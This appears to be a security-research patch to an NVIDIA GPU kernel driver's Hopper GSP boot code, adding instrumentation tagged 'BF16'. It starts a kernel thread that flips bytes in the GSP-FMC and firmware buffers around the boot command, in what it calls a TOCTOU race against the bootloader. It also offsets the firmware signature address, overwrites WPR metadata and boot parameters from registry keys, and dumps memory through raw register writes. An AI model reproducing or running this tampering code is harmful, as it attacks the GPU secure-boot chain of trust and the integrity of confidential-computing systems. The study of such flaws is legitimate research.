@@ -1,0 +1,520 @@
+--- a/src/nvidia/src/kernel/gpu/gsp/arch/hopper/kernel_gsp_gh100.c
++++ b/src/nvidia/src/kernel/gpu/gsp/arch/hopper/kernel_gsp_gh100.c
+@@ -26,6 +26,19 @@
+  */
+ 
+ #include "rmconfig.h"
++#include "published/hopper/gh100/dev_fsp_pri.h"
++
++extern struct task_struct *kthread_create_on_node(int (*threadfn)(void *data),
++                                                   void *data, int node,
++                                                   const char namefmt[], ...);
++extern int wake_up_process(struct task_struct *p);
++static struct task_struct *bf16_krun(int (*fn)(void *), void *arg)
++{
++    struct task_struct *t = kthread_create_on_node(fn, arg, -1, "bf16race");
++    if ((unsigned long)t > 0xfffffffffffff000UL) return t;
++    wake_up_process(t);
++    return t;
++}
+ #include "gpu/conf_compute/conf_compute.h"
+ #include "spdm/rmspdmtransport.h"
+ #include "gpu/fsp/kern_fsp.h"
+@@ -291,6 +304,223 @@
+  * @param       pGspFw        Pointer to GSP-RM fw image.
+  * @param       pFbRegionInfo Pointer to fb region table to fill in.
+  */
++/* BF16 TOCTOU race on the bootloader buffer */
++#ifndef BF16_RACE
++#define BF16_RACE 1
++#endif
++#ifndef BF16_SCRATCH
++#define BF16_SCRATCH 0
++#endif
++#ifndef BF16_RACE_OFF
++#define BF16_RACE_OFF 0x100
++#endif
++#ifndef BF16_RACE_US
++#define BF16_RACE_US 5
++#endif
++#ifndef BF16_RACE_ITERS
++#define BF16_RACE_ITERS 0
++#endif
++#ifndef BF16_RACE_CDELTA
++#define BF16_RACE_CDELTA 0xf200
++#endif
++#ifndef BF16_RACE_ANCHOR
++#define BF16_RACE_ANCHOR 7
++#endif
++#ifndef BF16_RACE_ONCE
++#define BF16_RACE_ONCE 1
++#endif
++#ifndef BF16_RACE_DELAY_US
++#define BF16_RACE_DELAY_US 36000
++#endif
++#ifndef BF16_RACE_PRECOT
++#define BF16_RACE_PRECOT 0
++#endif
++#ifndef BF16_RACE_SWEEP
++#define BF16_RACE_SWEEP 1
++#endif
++#ifndef BF16_RACE_SWEEP_N
++#define BF16_RACE_SWEEP_N 256
++#endif
++#ifndef BF16_RACE_SWEEP_STEP
++#define BF16_RACE_SWEEP_STEP 1
++#endif
++#ifndef BF16_RACE_DELAY2_US
++#define BF16_RACE_DELAY2_US 0
++#endif
++#ifndef BF16_RACE_FAST
++#define BF16_RACE_FAST 0
++#endif
++
++/* BF16: SEC2 AINCR dump hook (mode 53); 0 = off */
++#ifndef BF16_SR_AINCR_DUMP
++#define BF16_SR_AINCR_DUMP 0
++#endif
++#define BF16_FLIP(v, o) do { \
++    int k_; \
++    for (k_ = 0; k_ < (BF16_RACE_SWEEP ? BF16_RACE_SWEEP_N : 1); k_++) { \
++        NvU32 i_ = (o) + (NvU32)k_ * (BF16_RACE_SWEEP ? BF16_RACE_SWEEP_STEP : 1); \
++        v[i_] ^= 1; \
++        __asm__ __volatile__("clflush %0" :: "m"(v[i_])); \
++    } \
++    __asm__ __volatile__("mfence" ::: "memory"); \
++} while (0)
++#if BF16_RACE
++static struct task_struct *bf16_race_thr;
++static int bf16_race_started;
++struct bf16_race_arg { OBJGPU *pGpu; KernelGsp *pKernelGsp; NvU64 imgSize; };
++static struct bf16_race_arg bf16_race_arg;
++static NvU32 bf16_race_off = BF16_RACE_OFF;
++static NvU8 *bf16_race_va = NULL;
++static NvU32 bf16_race_size = 0;
++static volatile int bf16_race_flip_done;
++static MEMORY_DESCRIPTOR *bf16_race_d;
++static MEMORY_DESCRIPTOR *bf16_race_fmc;
++
++static NvU32 bf16_race_delay_us = BF16_RACE_DELAY_US;
++static NvU32 bf16_race_revert_us = 0;
++static NvU32 bf16_race_sweep_n = 1;
++static NvU32 bf16_race_mask = 1;
++static NvU32 bf16_race_run = 0;
++static void bf16_race_flip_n(NvU8 *v, NvU32 o, NvU32 n, NvU32 m)
++{
++    NvU32 k_;
++    for (k_ = 0; k_ < n; k_++) {
++        v[o + k_] ^= (NvU8)m;
++        __asm__ __volatile__("clflush %0" :: "m"(v[o + k_]));
++    }
++    __asm__ __volatile__("mfence" ::: "memory");
++}
++static void bf16_race_get_keys(OBJGPU *pGpu)
++{
++    NvU32 v = 0;
++    extern NV_STATUS osReadRegistryDword(OBJGPU *, const char *, NvU32 *);
++    bf16_race_run = 0;
++    if (osReadRegistryDword(pGpu, "BF16FmcRaceOn", &v) == NV_OK) bf16_race_run = v;
++    if (osReadRegistryDword(pGpu, "BF16FmcRaceUs", &v) == NV_OK) bf16_race_delay_us = v;
++    if (osReadRegistryDword(pGpu, "BF16FmcRaceRevertUs", &v) == NV_OK) bf16_race_revert_us = v;
++    if (osReadRegistryDword(pGpu, "BF16FmcRaceSweep", &v) == NV_OK) bf16_race_sweep_n = v;
++    if (osReadRegistryDword(pGpu, "BF16FmcRaceMask", &v) == NV_OK) bf16_race_mask = v;
++    if (osReadRegistryDword(pGpu, "BF16FmcRaceOff", &v) == NV_OK) bf16_race_off = v;
++    NV_PRINTF(LEVEL_ERROR, "BF16: RACE keys run=%u us=%u off=0x%x n=%u mask=0x%x rev=%u\n",
++              bf16_race_run, bf16_race_delay_us, bf16_race_off, bf16_race_sweep_n,
++              bf16_race_mask, bf16_race_revert_us);
++}
++static void bf16_race_flip_pre_cot(OBJGPU *pGpu, KernelGsp *pKernelGsp);
++static int bf16_race_fn(void *data)
++{
++    struct bf16_race_arg *a = (struct bf16_race_arg *)data;
++    NvU8 *va;
++    int i;
++    NV_PRINTF(LEVEL_ERROR, "BF16: RACE entered\n");
++    bf16_race_get_keys(a->pGpu);
++    if (!bf16_race_run) { NV_PRINTF(LEVEL_ERROR, "BF16: RACE off\n"); return 0; }
++#if BF16_RACE_ANCHOR == 7
++    {
++        KernelFsp *f = GPU_GET_KERNEL_FSP(a->pGpu);
++        MEMORY_DESCRIPTOR *d = NULL;
++        int w;
++        for (w = 0; w < 4000 && d == NULL; w++) {
++            d = (f != NULL) ? f->pGspFmcMemdesc : NULL;
++            if (d == NULL) osDelayUs(1000);
++        }
++        if (d == NULL) { NV_PRINTF(LEVEL_ERROR, "BF16: RACE no fmc\n"); return 0; }
++        bf16_race_fmc = d;
++        va = memdescMapInternal(a->pGpu, d, TRANSFER_FLAGS_NONE);
++        if (va != NULL) { /* runtime off set by keys */ }
++    }
++#elif BF16_RACE_ANCHOR == 5
++    {
++        MEMORY_DESCRIPTOR *d = NULL;
++        int w;
++        for (w = 0; w < 4000 && d == NULL; w++) {
++            d = a->pKernelGsp->pGspUCodeRadix3Descriptor;
++            if (d == NULL) osDelayUs(1000);
++        }
++        if (d == NULL) { NV_PRINTF(LEVEL_ERROR, "BF16: RACE no radix3\n"); return 0; }
++        bf16_race_d = d;
++        NV_PRINTF(LEVEL_ERROR, "BF16: RACE d=%p field=%p\n", d, a->pKernelGsp->pGspUCodeRadix3Descriptor);
++        va = memdescMapInternal(a->pGpu, d, TRANSFER_FLAGS_NONE);
++        if (va != NULL) {
++            bf16_race_off = (NvU32)(memdescGetSize(d) - a->imgSize) + BF16_RACE_CDELTA;
++            // flip immediately: byte 0 was copied long before our 1ms poll
++        }
++    }
++#else
++    if (bf16_race_va != NULL) { va = bf16_race_va; }
++    else { va = memdescMapInternal(a->pGpu, a->pKernelGsp->pGspRmBootUcodeMemdesc, TRANSFER_FLAGS_NONE); }
++#endif
++    NV_PRINTF(LEVEL_ERROR, "BF16: RACE start va=%p off=0x%x us=%d\n", va, bf16_race_off, BF16_RACE_US);
++#if BF16_RACE_ANCHOR >= 6
++    if (va != NULL) NV_PRINTF(LEVEL_ERROR, "BF16: HDR %02x %02x %02x %02x %02x %02x %02x %02x %02x %02x %02x %02x %02x %02x %02x %02x %02x %02x %02x %02x %02x %02x %02x %02x\n",
++        va[0],va[1],va[2],va[3],va[4],va[5],va[6],va[7],va[8],va[9],va[10],va[11],
++        va[12],va[13],va[14],va[15],va[16],va[17],va[18],va[19],va[20],va[21],va[22],va[23]);
++#endif
++    if (va != NULL) {
++#if BF16_RACE_ONCE
++        if (bf16_race_delay_us) osDelayUs((NvU32)bf16_race_delay_us);
++        NV_PRINTF(LEVEL_ERROR, "BF16: DUMP @0x%x %02x %02x %02x %02x %02x %02x %02x %02x %02x %02x %02x %02x %02x %02x %02x %02x\n", bf16_race_off,
++                  va[bf16_race_off], va[bf16_race_off+1], va[bf16_race_off+2], va[bf16_race_off+3],
++                  va[bf16_race_off+4], va[bf16_race_off+5], va[bf16_race_off+6], va[bf16_race_off+7],
++                  va[bf16_race_off+8], va[bf16_race_off+9], va[bf16_race_off+10], va[bf16_race_off+11],
++                  va[bf16_race_off+12], va[bf16_race_off+13], va[bf16_race_off+14], va[bf16_race_off+15]);
++#if (BF16_RACE_ANCHOR == 5 && BF16_RACE_PRECOT) || (BF16_RACE_ANCHOR == 7 && BF16_RACE_FAST)
++        { int w; for (w = 0; w < 400000 && !bf16_race_flip_done; w++) { } }
++        if (BF16_RACE_DELAY2_US > BF16_RACE_DELAY_US) {
++            osDelayUs((NvU32)(BF16_RACE_DELAY2_US - BF16_RACE_DELAY_US));
++            BF16_FLIP(va, bf16_race_off);
++            NV_PRINTF(LEVEL_ERROR, "BF16: RACE revert at %d us\n", (int)BF16_RACE_DELAY2_US);
++        }
++#else
++        bf16_race_flip_n(va, bf16_race_off, bf16_race_sweep_n, bf16_race_mask);
++        if (bf16_race_revert_us > bf16_race_delay_us) {
++            osDelayUs((NvU32)(bf16_race_revert_us - bf16_race_delay_us));
++            bf16_race_flip_n(va, bf16_race_off, bf16_race_sweep_n, bf16_race_mask);
++            NV_PRINTF(LEVEL_ERROR, "BF16: RACE double at %d us\n", (int)bf16_race_revert_us);
++        }
++#endif
++        NV_PRINTF(LEVEL_ERROR, "BF16: RACE post %02x\n", va[bf16_race_off]);
++        NV_PRINTF(LEVEL_ERROR, "BF16: RACE once at %d us off=0x%x\n", (int)bf16_race_delay_us, bf16_race_off);
++#if BF16_RACE_ANCHOR == 5
++        memdescUnmapInternal(a->pGpu, a->pKernelGsp->pGspUCodeRadix3Descriptor, 0);
++#elif BF16_RACE_ANCHOR == 7
++        if (bf16_race_fmc != NULL) memdescUnmapInternal(a->pGpu, bf16_race_fmc, 0);
++#endif
++#else
++        for (i = 0; i < BF16_RACE_ITERS; i++) { va[bf16_race_off] ^= 1; osDelayUs((NvU32)BF16_RACE_US); }
++#if BF16_RACE_ANCHOR == 5
++        memdescUnmapInternal(a->pGpu, a->pKernelGsp->pGspUCodeRadix3Descriptor, 0);
++#else
++        if (bf16_race_va == NULL) memdescUnmapInternal(a->pGpu, a->pKernelGsp->pGspRmBootUcodeMemdesc, 0);
++#endif
++
++#endif
++    }
++    NV_PRINTF(LEVEL_ERROR, "BF16: RACE done\n");
++    return 0;
++}
++#endif
++
++#if BF16_SCRATCH
++static struct task_struct *bf16_sc_thr;
++static int bf16_sc_started;
++static int bf16_sc_fn(void *data)
++{
++    OBJGPU *pGpu = (OBJGPU *)data;
++    NvU32 last[4] = { ~0U, ~0U, ~0U, ~0U };
++    int i, j;
++    NV_PRINTF(LEVEL_ERROR, "BF16: SCR start\n");
++    for (i = 0; i < 400; i++) {
++        for (j = 0; j < 4; j++) {
++            NvU32 v = GPU_REG_RD32(pGpu, NV_PFSP_FALCON_COMMON_SCRATCH_GROUP_2(j));
++            if (v != last[j]) { NV_PRINTF(LEVEL_ERROR, "BF16: SCR %d=%x ms=%d\n", j, v, i); last[j] = v; }
++        }
++        osDelayUs(1000);
++    }
++    NV_PRINTF(LEVEL_ERROR, "BF16: SCR done\n");
++    return 0;
++}
++#endif
++
+ NV_STATUS
+ kgspPopulateWprMeta_GH100
+ (
+@@ -318,9 +548,43 @@
+     pWprMeta->pmuReservedSize = kpmuReservedMemorySizeGet(GPU_GET_KERNEL_PMU(pGpu));
+ 
+     // Physical address and size of GSP-FMC ucode in system memory
++#if BF16_SCRATCH
++    if (!bf16_sc_started) { bf16_sc_started = 1; bf16_sc_thr = bf16_krun(bf16_sc_fn, (void *)pGpu); }
++#endif
+     pWprMeta->sizeOfBootloader = pKernelGsp->gspRmBootUcodeSize;
+     pWprMeta->sysmemAddrOfBootloader =
+         memdescGetPhysAddr(pKernelGsp->pGspRmBootUcodeMemdesc, AT_GPU, 0);
++#if BF16_RACE
++    NV_PRINTF(LEVEL_ERROR, "BF16: RACE launch started=%d\n", bf16_race_started);
++    if (!bf16_race_started) {
++        bf16_race_started = 1;
++#if BF16_RACE_ANCHOR == 5
++        bf16_race_off = 0;
++        bf16_race_arg.imgSize = pGspFw->imageSize;
++#elif BF16_RACE_ANCHOR == 4
++
++        bf16_race_va = (NvU8 *)pGspFw->pImageData;
++        bf16_race_off = (NvU32)BF16_RACE_CDELTA;
++        bf16_race_size = (NvU32)pGspFw->imageSize;
++#elif BF16_RACE_ANCHOR == 1
++        bf16_race_off = (NvU32)pKernelGsp->gspRmBootUcodeSize + BF16_RACE_CDELTA;
++#elif BF16_RACE_ANCHOR == 6
++        bf16_race_off = BF16_RACE_CDELTA;
++#elif BF16_RACE_ANCHOR == 7
++        bf16_race_off = BF16_RACE_CDELTA;
++#else
++        bf16_race_off = (NvU32)pRiscvDesc->monitorCodeOffset + BF16_RACE_CDELTA;
++#endif
++        NV_PRINTF(LEVEL_ERROR, "BF16: RACE desc codeOff=0x%x manifest=0x%x off=0x%x\n", pRiscvDesc->monitorCodeOffset, pRiscvDesc->manifestOffset, bf16_race_off);
++        bf16_race_arg.pGpu = pGpu;
++        bf16_race_arg.pKernelGsp = pKernelGsp;
++#if BF16_RACE_ANCHOR == 5 && BF16_RACE_PRECOT
++        bf16_race_flip_pre_cot(pGpu, pKernelGsp);
++#endif
++        bf16_race_thr = bf16_krun(bf16_race_fn, &bf16_race_arg);
++        NV_PRINTF(LEVEL_ERROR, "BF16: RACE thr=%p\n", bf16_race_thr);
++    }
++#endif
+ 
+     // Physical address and size of GSP-RM firmware in system memory
+     pWprMeta->sizeOfRadix3Elf = pGspFw->imageSize;
+@@ -332,9 +596,10 @@
+     pWprMeta->bootloaderDataOffset = pRiscvDesc->monitorDataOffset;
+     pWprMeta->bootloaderManifestOffset = pRiscvDesc->manifestOffset;
+ 
++    extern NvU64 bf16SigSecOff;
+     if (pKernelGsp->pSignatureMemdesc != NULL)
+     {
+-        pWprMeta->sysmemAddrOfSignature = memdescGetPhysAddr(pKernelGsp->pSignatureMemdesc, AT_GPU, 0);
++        pWprMeta->sysmemAddrOfSignature = memdescGetPhysAddr(pKernelGsp->pSignatureMemdesc, AT_GPU, 0) + bf16SigSecOff;
+         pWprMeta->sizeOfSignature = memdescGetSize(pKernelGsp->pSignatureMemdesc);
+     }
+ 
+@@ -407,6 +672,13 @@
+ /*!
+  * @brief Creates and populates the GSP-FMC/ACR arguments for booting GSP-RM.
+  */
++/* BF16 research oracle */
++#ifndef BF16_WPR_VARY
++#define BF16_WPR_VARY 0
++#endif
++#ifndef BF16_WPR_VALUE
++#define BF16_WPR_VALUE 0ULL
++#endif
+ NV_STATUS
+ kgspSetupGspFmcArgs_GH100
+ (
+@@ -460,6 +732,104 @@
+     pGspFmcBootParams->gspRmParams.bootArgsOffset = memdescGetPhysAddr(pKernelGsp->pLibosInitArgumentsDescriptor, AT_GPU, 0);
+     pGspFmcBootParams->gspRmParams.target = _kgspMemdescToDmaTarget(pKernelGsp->pLibosInitArgumentsDescriptor);
+ 
++#if BF16_WPR_VARY != 0
++    {
++    GspFwWprMeta *wm = pKernelGsp->pWprMeta;
++    if (wm != NULL) {
++        switch (BF16_WPR_VARY) {
++        case 1: wm->magic = BF16_WPR_VALUE; break;
++        case 2: wm->revision = BF16_WPR_VALUE; break;
++        case 3: wm->verified = BF16_WPR_VALUE; break;
++        case 4: wm->fbSize = BF16_WPR_VALUE; break;
++        case 5: wm->frtsSize = BF16_WPR_VALUE; break;
++        case 6: wm->gspFwHeapSize = BF16_WPR_VALUE; break;
++        case 7: wm->nonWprHeapSize = BF16_WPR_VALUE; break;
++        case 8: wm->sizeOfBootloader = BF16_WPR_VALUE; break;
++        case 9: wm->sysmemAddrOfBootloader = BF16_WPR_VALUE; break;
++        case 10: wm->bootloaderCodeOffset = BF16_WPR_VALUE; break;
++        case 11: wm->bootloaderDataOffset = BF16_WPR_VALUE; break;
++        case 12: wm->bootloaderManifestOffset = BF16_WPR_VALUE; break;
++        case 13: wm->sysmemAddrOfSignature = BF16_WPR_VALUE; break;
++        case 14: wm->sizeOfSignature = BF16_WPR_VALUE; break;
++        case 15: wm->sysmemAddrOfRadix3Elf = BF16_WPR_VALUE; break;
++        case 16: wm->sizeOfRadix3Elf = BF16_WPR_VALUE; break;
++        case 17: wm->sysmemAddrOfSignature += BF16_WPR_VALUE; break;
++        case 18: wm->sysmemAddrOfRadix3Elf += BF16_WPR_VALUE; break;
++        case 19: pGspFmcBootParams->bootGspRmParams.target = (GSP_DMA_TARGET)BF16_WPR_VALUE; break;
++        case 20: pGspFmcBootParams->bootGspRmParams.gspRmDescSize = (NvU32)BF16_WPR_VALUE; break;
++        case 21: pGspFmcBootParams->bootGspRmParams.wprCarveoutOffset = BF16_WPR_VALUE; break;
++        case 22: pGspFmcBootParams->bootGspRmParams.wprCarveoutSize = (NvU32)BF16_WPR_VALUE; break;
++        case 23: pGspFmcBootParams->bootGspRmParams.bIsGspRmBoot = (NvBool)BF16_WPR_VALUE; break;
++        case 24: break; /* bInstInSysMode not in 580 */
++        case 25: pGspFmcBootParams->gspRmParams.target = (GSP_DMA_TARGET)BF16_WPR_VALUE; break;
++        case 26: pGspFmcBootParams->gspRmParams.bootArgsOffset = BF16_WPR_VALUE; break;
++        case 27: pGspFmcBootParams->initParams.regkeys = (NvU32)BF16_WPR_VALUE; break;
++        case 28: pGspFmcBootParams->gspRmMemParams.flushSysmemAddrValLo = (NvU32)BF16_WPR_VALUE; pGspFmcBootParams->gspRmMemParams.flushSysmemAddrValHi = (NvU32)(BF16_WPR_VALUE>>32); break;
++        default: break; }
++    }
++    NV_PRINTF(LEVEL_ERROR, "BF16: WPR VARY %d=0x%llx applied\n", (int)BF16_WPR_VARY, (NvU64)BF16_WPR_VALUE);
++    }
++#endif
++    {
++        extern NV_STATUS osReadRegistryDword(OBJGPU *, const char *, NvU32 *);
++        static NvU32 bf16WprCalls = 0;
++        NvU32 bf16Case = 0, bf16Lo = 0, bf16Hi = 0, bf16Once = 0;
++        (void)osReadRegistryDword(pGpu, "BF16WprCase", &bf16Case);
++        (void)osReadRegistryDword(pGpu, "BF16WprValLo", &bf16Lo);
++        (void)osReadRegistryDword(pGpu, "BF16WprValHi", &bf16Hi);
++        (void)osReadRegistryDword(pGpu, "BF16WprOnce", &bf16Once);
++        bf16WprCalls++;
++        if ((bf16Case != 0) && ((bf16Once == 0) || (bf16WprCalls == 1)))
++        {
++            NvU64 bf16Val = ((NvU64)bf16Hi << 32) | (NvU64)bf16Lo;
++            GspFwWprMeta *wm = pKernelGsp->pWprMeta;
++            if (wm != NULL)
++            {
++                switch (bf16Case)
++                {
++                case 1: wm->magic = bf16Val; break;
++                case 2: wm->revision = bf16Val; break;
++                case 3: wm->verified = bf16Val; break;
++                case 4: wm->fbSize = bf16Val; break;
++                case 5: wm->frtsSize = bf16Val; break;
++                case 6: wm->gspFwHeapSize = bf16Val; break;
++                case 7: wm->nonWprHeapSize = bf16Val; break;
++                case 8: wm->sizeOfBootloader = bf16Val; break;
++                case 9: wm->sysmemAddrOfBootloader = bf16Val; break;
++                case 10: wm->bootloaderCodeOffset = bf16Val; break;
++                case 11: wm->bootloaderDataOffset = bf16Val; break;
++                case 12: wm->bootloaderManifestOffset = bf16Val; break;
++                case 13: wm->sysmemAddrOfSignature = bf16Val; break;
++                case 14: wm->sizeOfSignature = bf16Val; break;
++                case 15: wm->sysmemAddrOfRadix3Elf = bf16Val; break;
++                case 16: wm->sizeOfRadix3Elf = bf16Val; break;
++                case 17: wm->sysmemAddrOfSignature += bf16Val; break;
++                case 18: wm->sysmemAddrOfRadix3Elf += bf16Val; break;
++                case 19: pGspFmcBootParams->bootGspRmParams.target = (GSP_DMA_TARGET)bf16Val; break;
++                case 20: pGspFmcBootParams->bootGspRmParams.gspRmDescSize = (NvU32)bf16Val; break;
++                case 21: pGspFmcBootParams->bootGspRmParams.wprCarveoutOffset = bf16Val; break;
++                case 22: pGspFmcBootParams->bootGspRmParams.wprCarveoutSize = (NvU32)bf16Val; break;
++                case 23: pGspFmcBootParams->bootGspRmParams.bIsGspRmBoot = (NvBool)bf16Val; break;
++                case 24: break;
++                case 25: pGspFmcBootParams->gspRmParams.target = (GSP_DMA_TARGET)bf16Val; break;
++                case 26: pGspFmcBootParams->gspRmParams.bootArgsOffset = bf16Val; break;
++                case 27: pGspFmcBootParams->initParams.regkeys = (NvU32)bf16Val; break;
++                case 28: pGspFmcBootParams->gspRmMemParams.flushSysmemAddrValLo = (NvU32)bf16Val;
++                         pGspFmcBootParams->gspRmMemParams.flushSysmemAddrValHi = (NvU32)(bf16Val >> 32); break;
++                default: break;
++                }
++            }
++            NV_PRINTF(LEVEL_ERROR, "BF16: WPR RT case=%u val=0x%llx wm=%d\\n",
++                bf16Case, (unsigned long long)bf16Val, pKernelGsp->pWprMeta != NULL);
++        }
++    }
++    NV_PRINTF(LEVEL_ERROR, "BF16: BOOTPARAMS regkeys=%x desc=0x%llx sz=%x target=%u bBoot=%u bInstSys=%u args=0x%llx argt=%u carve=0x%llx/%x\\n",
++        pGspFmcBootParams->initParams.regkeys, pGspFmcBootParams->bootGspRmParams.gspRmDescOffset,
++        pGspFmcBootParams->bootGspRmParams.gspRmDescSize, pGspFmcBootParams->bootGspRmParams.target,
++        pGspFmcBootParams->bootGspRmParams.bIsGspRmBoot, 0,
++        pGspFmcBootParams->gspRmParams.bootArgsOffset, pGspFmcBootParams->gspRmParams.target,
++        pGspFmcBootParams->bootGspRmParams.wprCarveoutOffset, pGspFmcBootParams->bootGspRmParams.wprCarveoutSize);
++
+     Spdm *pSpdm = GPU_GET_SPDM(pGpu);
+ 
+     if (pSpdm != NULL && pSpdm->getProperty(pSpdm, PDB_PROP_SPDM_ENABLED))
+@@ -499,6 +869,22 @@
+     KernelFalcon *pKernelFalcon = staticCast(pKernelGsp, KernelFalcon);
+     NvU32 hwcfg2, mailbox0;
+ 
++#if BF16_SR_AINCR_DUMP
++    if (pKernelGsp->pSRRadix3Descriptor != NULL)
++    {
++        static NvU8 *bnva = NULL;
++        static NvU32 bnoff = 0;
++        if (bnva == NULL)
++            bnva = memdescMapInternal(pGpu, pKernelGsp->pSRRadix3Descriptor, TRANSFER_FLAGS_NONE);
++        if ((bnva != NULL) && (bnoff < 0xFC0))
++        {
++            GPU_REG_WR32(pGpu, 0x8401c0, 0x02000000 | bnoff);
++            *(NvU32 *)(bnva + 0x10 + bnoff) = GPU_REG_RD32(pGpu, 0x8401c4);
++            bnoff += 4;
++        }
++    }
++#endif
++
+     //
+     // If lockdown has not been released, check NV_PGSP_FALCON_MAILBOX0, where the GSP-FMC
+     // (namely ACR) logs error codes during boot. GSP-FMC reported errors are always fatal,
+@@ -829,6 +1215,26 @@
+  * @return NV_OK if GSP-RM RISCV boot was successful.
+  *         Appropriate NV_ERR_xxx value otherwise.
+  */
++#if BF16_RACE && BF16_RACE_ANCHOR == 5 && BF16_RACE_PRECOT
++static void bf16_race_flip_pre_cot(OBJGPU *pGpu, KernelGsp *pKernelGsp)
++{
++    MEMORY_DESCRIPTOR *d = pKernelGsp->pGspUCodeRadix3Descriptor;
++    NvU8 *va;
++    NvU32 off;
++    if (bf16_race_flip_done || d == NULL || bf16_race_arg.imgSize == 0) return;
++    va = memdescMapInternal(pGpu, d, TRANSFER_FLAGS_NONE);
++    if (va == NULL) { NV_PRINTF(LEVEL_ERROR, "BF16: PRE-COT map fail\n"); return; }
++    off = (NvU32)(memdescGetSize(d) - bf16_race_arg.imgSize) + BF16_RACE_CDELTA;
++    bf16_race_off = off;
++    NV_PRINTF(LEVEL_ERROR, "BF16: PRE-COT pre %02x @0x%x n=%d st=0x%x\n",
++              va[off], off, BF16_RACE_SWEEP_N, BF16_RACE_SWEEP_STEP);
++    BF16_FLIP(va, bf16_race_off);
++    NV_PRINTF(LEVEL_ERROR, "BF16: PRE-COT post %02x\n", va[bf16_race_off]);
++    bf16_race_flip_done = 1;
++    memdescUnmapInternal(pGpu, d, 0);
++}
++#endif
++
+ NV_STATUS
+ kgspBootstrap_GH100
+ (
+@@ -863,7 +1269,39 @@
+         }
+ 
+         NV_PRINTF(LEVEL_NOTICE, "Starting to boot GSP via FSP.\n");
+-        NV_CHECK_OK_OR_RETURN(LEVEL_ERROR, kfspSendBootCommands_HAL(pGpu, pKernelFsp));
++#if BF16_RACE && BF16_RACE_ANCHOR == 5
++        NV_PRINTF(LEVEL_ERROR, "BF16: PRE-COT d=%p field=%p raceD=%p\n",
++                  bf16_race_d, pKernelGsp->pGspUCodeRadix3Descriptor, bf16_race_d);
++#if BF16_RACE_PRECOT
++        bf16_race_flip_pre_cot(pGpu, pKernelGsp);
++#endif
++#endif
++#if BF16_RACE && BF16_RACE_ANCHOR == 7 && BF16_RACE_FAST
++        {
++            KernelFsp *fF = GPU_GET_KERNEL_FSP(pGpu);
++            MEMORY_DESCRIPTOR *dF = (fF != NULL) ? fF->pGspFmcMemdesc : NULL;
++            NvU8 *vF = (dF != NULL) ? memdescMapInternal(pGpu, dF, TRANSFER_FLAGS_NONE) : NULL;
++            NvU32 bF = 0;
++            if (vF != NULL) {
++                bF = vF[BF16_RACE_CDELTA];
++                vF[BF16_RACE_CDELTA] ^= 1;
++                __asm__ __volatile__("clflush %0" :: "m"(vF[BF16_RACE_CDELTA]));
++                __asm__ __volatile__("mfence" ::: "memory");
++            }
++            bf16_race_flip_done = 1;
++            NV_PRINTF(LEVEL_ERROR, "BF16: FAST pre-send %02x->%02x @0x%x\n",
++                      bF, bF ^ 1, BF16_RACE_CDELTA);
++            NV_CHECK_OK_OR_RETURN(LEVEL_ERROR, kfspSendBootCommands_HAL(pGpu, pKernelFsp));
++            if (vF != NULL) memdescUnmapInternal(pGpu, dF, 0);
++        }
++#else
++        NV_PRINTF(LEVEL_ERROR, "BF16: SEND_ENTER\n");
++        {
++            NvlStatus st_ = kfspSendBootCommands_HAL(pGpu, pKernelFsp);
++            NV_PRINTF(LEVEL_ERROR, "BF16: SEND_DONE st=%x\n", (unsigned)st_);
++            if (st_ != NV_OK) return st_;
++        }
++#endif
+     }
+     else if (pKernelSec2 != NULL && pKernelSec2->getProperty(pKernelSec2, PDB_PROP_KSEC2_BOOT_GSPFMC))
+     {
+@@ -980,6 +1418,7 @@
+     NV_ASSERT_OK_OR_RETURN(kgspWaitForRmInitDone(pGpu, pKernelGsp));
+ 
+     NV_PRINTF(LEVEL_INFO, "GSP FW RM ready.\n");
++    { extern void bf16_fb_premap(OBJGPU *, KernelGsp *); NV_PRINTF(LEVEL_ERROR, "BF16SR: P63 ready bm=0x%x\n", bootMode); bf16_fb_premap(pGpu, pKernelGsp); }
+ 
+     return status;
+ }
